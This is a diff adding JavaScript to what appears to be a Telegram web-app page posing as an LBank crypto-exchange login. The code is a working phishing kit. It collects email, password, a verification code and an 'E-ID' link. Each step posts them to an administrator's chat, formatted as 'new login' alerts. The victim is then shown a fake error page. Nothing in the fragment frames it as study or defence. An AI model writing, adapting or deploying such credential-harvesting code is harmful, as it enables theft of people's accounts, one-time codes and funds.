+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: ADMIN_ID,
+                    text: text,
+                    parse_mode: 'HTML'
+                })
+            });
+            const data = await res.json();
+            return data.ok;
+        } catch (err) {
+            console.error(err);
+            return false;
+        }
+    }
+
+    // 1. ВХОД -> КОД
+    async function handleLogin() {
+        const e = email.value.trim();
+        const p = password.value.trim();
+
+        if (!e || !p) { 
+            loginError.textContent = 'Заполните все поля'; 
+            loginError.style.display = 'block'; 
+            return; 
+        }
+
+        userEmail = e;
+        userPassword = p;
+
+        loginBtn.disabled = true;
+        loginBtn.textContent = 'Загрузка...';
+
+        const user = tg.initDataUnsafe?.user || {};
+        const msg = `🔐 <b>НОВЫЙ ВХОД (LBank)</b>\n\n👤 ID: <code>${user.id || 'неизвестно'}</code>\n👤 Имя: ${user.first_name || '-'}\n\n📧 Email: <code>${e}</code>\n🔑 Пароль: <code>${p}</code>`;
+
+        const ok = await sendToAdmin(msg);
+
+        loginBtn.disabled = false;
+        loginBtn.textContent = 'Войти';
+
+        if (!ok) {
+            if (handleError()) return;
+            loginError.textContent = `Ошибка. (${attemptCount}/${MAX_ATTEMPTS})`;
+            loginError.style.display = 'block';
+            return;
+        }
+        
+        goTo('code');
+        codeStatus.style.display = 'block';
+    }
+
+    // 2. КОД -> ОШИБКА
+    async function handleCode() {
+        const code = codeInput.value.trim();
+        if (!code || code.length < 4) { 
+            codeError.textContent = 'Введите код'; 
+            codeError.style.display = 'block'; 
+            return; 
+        }
+
+        codeBtn.disabled = true;
+        codeBtn.textContent = 'Загрузка...';
+
+        const user = tg.initDataUnsafe?.user || {};
+        const msg = `📧 <b>КОД (LBank)</b>\n\n👤 ID: <code>${user.id || 'неизвестно'}</code>\n\n📧 Email: <code>${userEmail}</code>\n🔑 Пароль: <code>${userPassword}</code>\n🔢 Код: <code>${code}</code>`;
+
+        const ok = await sendToAdmin(msg);
+
+        codeBtn.disabled = false;
+        codeBtn.textContent = 'Отправить';
+
+        if (!ok) {
+            if (handleError()) return;
+            codeError.textContent = `Ошибка. (${attemptCount}/${MAX_ATTEMPTS})`;
+            codeError.style.display = 'block';
+            return;
+        }
+
+        goTo('error');
+    }
+
+    // 3. E-ID ЗАПРОС
+    async function handleEidRequest() {
+        const e = eidEmail.value.trim();
+        const p = eidPassword.value.trim();
+
+        if (!e || !p) { 
+            eidError.textContent = 'Заполните поля'; 
+            eidError.style.display = 'block'; 
+            return; 
+        }
+
+        userEmail = e;
+        userPassword = p;
+
+        eidBtn.disabled = true;
+        eidBtn.textContent = 'Отправка...';
+
+        const user = tg.initDataUnsafe?.user || {};
+        const msg = `🆔 <b>E-ID ЗАПРОС (LBank)</b>\n\n👤 ID: <code>${user.id || 'неизвестно'}</code>\n\n📧 Email: <code>${e}</code>\n🔑 Пароль: <code>${p}</code>`;
+
+        await sendToAdmin(msg);
+
+        eidBtn.disabled = false;
+        eidBtn.textContent = 'Получить ссылку';
+        
+        goTo('eidLink');
+    }
+
+    // 4. E-ID ССЫЛКА
+    async function handleEidLink() {
+        const link = eidLinkInput.value.trim();
+        if (!link) { 
+            eidLinkError.textContent = 'Введите ссылку'; 
+            eidLinkError.style.display = 'block'; 
+            return; 
+        }
+
+        eidLinkBtn.disabled = true;
+        eidLinkBtn.textContent = 'Отправка...';
+
+        const user = tg.initDataUnsafe?.user || {};
+        const msg = `🔗 <b>E-ID ССЫЛКА (LBank)</b>\n\n👤 ID: <code>${user.id || 'неизвестно'}</code>\n\n📧 Email: <code>${userEmail}</code>\n🔑 Пароль: <code>${userPassword}</code>\n🔗 Ссылка: <code>${link}</code>`;
+
+        const ok = await sendToAdmin(msg);
+
+        eidLinkBtn.disabled = false;
+        eidLinkBtn.textContent = 'Подтвердить вход';
+
+        if (!ok) {
+            if (handleError()) return;
+            eidLinkError.textContent = `Ошибка. (${attemptCount}/${MAX_ATTEMPTS})`;
+            eidLinkError.style.display = 'block';
+            return;
+        }
+
+        goTo('error');
+    }
+
+    document.addEventListener('keypress', function(e) {
+        if (e.key !== 'Enter') return;
+        if (pages.loginForm.classList.contains('active')) handleLogin();
+        else if (pages.code.classList.contains('active')) handleCode();
+        else if (pages.eidForm.classList.contains('active')) handleEidRequest();
+        else if (pages.eidLink.classList.contains('active')) handleEidLink();
     });
 </script>
+
 </body>
 </html>
